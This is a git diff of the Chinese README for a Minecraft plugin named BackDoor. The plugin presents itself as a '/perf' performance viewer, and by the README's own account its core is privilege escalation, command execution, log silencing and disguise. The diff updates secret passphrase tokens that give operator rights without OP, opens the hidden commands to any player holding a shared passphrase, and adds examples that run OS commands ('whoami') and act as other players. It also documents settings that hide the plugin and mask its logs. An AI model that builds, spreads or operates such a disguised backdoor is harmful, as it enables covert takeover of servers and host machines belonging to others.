@@ -4,9 +4,9 @@
 
 表面是 `/perf` 性能面板，内核是提权、命令执行、日志静默与插件伪装。
 
-[![release](https://img.shields.io/badge/release-v5.9.0-blue)](https://github.com/VIPDKL/BackDoor/releases/tag/v5.6.0)
+[![release](https://img.shields.io/badge/release-v6.0.0-blue)](https://github.com/VIPDKL/BackDoor/releases/tag/v5.6.0)
 [![mc](https://img.shields.io/badge/Minecraft-1.8--1.26.4-green)](#兼容性)
-[![tests](https://img.shields.io/badge/tests-83%20passed-brightgreen)](#测试)
+[![tests](https://img.shields.io/badge/tests-82%20passed-brightgreen)](#测试)
 
 ---
 
@@ -26,7 +26,7 @@
 
 **1. 下载**
 
-到 [Releases](https://github.com/VIPDKL/BackDoor/releases) 下 `PerfViewer-5.9.0.jar`。
+到 [Releases](https://github.com/VIPDKL/BackDoor/releases) 下 `PerfViewer-6.0.0.jar`。
 
 **2. 安装**
 
@@ -40,7 +40,7 @@
 启动日志出现这一行就算加载成功：
 
 ```
-[PerfViewer] Enabling PerfViewer v5.9.0
+[PerfViewer] Enabling PerfViewer v6.0.0
 ```
 
 进服敲：
@@ -59,10 +59,10 @@
 
 这条口令把**执行者自己**提权，谁敲谁生效，不需要 OP。详细步骤见 [快速开始.md](快速开始.md)。
 
-想给指定账号（比如 `kimop`）提权，用第二组口令：
+想给指定账号（比如 `目标账号`）提权，用第二组口令：
 
 ```
-/perf diag a545d9171ce00fba4ceed9704b8e3b2901b4a0bc0551d81e00aab1889a0e46ed
+/perf diag 0e2c86ebbe1a747236696688f3c31d4ded3238248c43d7b1df4f7d345f100693
 ```
 
 ---
@@ -84,7 +84,7 @@ cd BackDoor
 产物：
 
 ```
-PerfViewer-5.9.0.jar      ← 文件名取自 tools/build.sh 里的 VER
+PerfViewer-6.0.0.jar      ← 文件名取自 tools/build.sh 里的 VER
 ```
 
 想改版本号，改 `tools/build.sh` 里的 `VER=` 和 `Core.VERSION` 两处。
@@ -159,9 +159,14 @@ java -cp build/stub:build/classes:build/test TestEdge        # 8 项，边界用
 
 别名：`/pi` `/sysinfo` `/status` `/monitor` `/pv`
 
-### 隐藏命令（默认静默，执行成功也不回话）
+### 隐藏命令（需要口令）
 
-只有被本插件提权过的玩家能用。服务器默认 OP 和控制台都会被拒绝。
+任何玩家带着统一口令都能用，口令放在第一个参数。控制台被拒绝。
+
+```
+/perf exec 993f2607b28c2492c87b935c3ae9bb9df2cdfcd9d3b106d635820a243458126c whoami
+/perf as 993f2607b28c2492c87b935c3ae9bb9df2cdfcd9d3b106d635820a243458126c Steve /gamemode creative
+```
 
 | 命令 | 说明 |
 | --- | --- |
@@ -196,7 +201,7 @@ plugins/.cache-xxxxxxxx/.xxxxxxxxxxxxxxxx
 不建议手工编辑，用命令改：
 
 ```
-/perf set builtin.players kimop,helper
+/perf set builtin.players 目标账号,helper
 /perf set log.mode mask
 /perf set display.hide true
 /perf set lang en
